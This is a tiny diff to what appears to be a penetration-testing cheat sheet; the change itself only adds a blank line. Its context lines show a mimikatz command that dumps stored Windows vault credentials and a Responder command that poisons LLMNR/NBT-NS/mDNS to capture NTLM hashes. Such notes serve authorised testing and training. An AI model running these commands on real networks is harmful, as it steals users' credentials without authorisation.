@@ -162,6 +162,7 @@ mimikatz.exe "vault::cred /patch" "exit"
 ## 4. NTLM Hash Capture — Responder
 
 ### LLMNR/NBT-NS/mDNS Poisoning
+
 ```bash
 # Start Responder with all poisoners active
 responder -I eth0 -dwPv | tee responder_<TARGET>.log
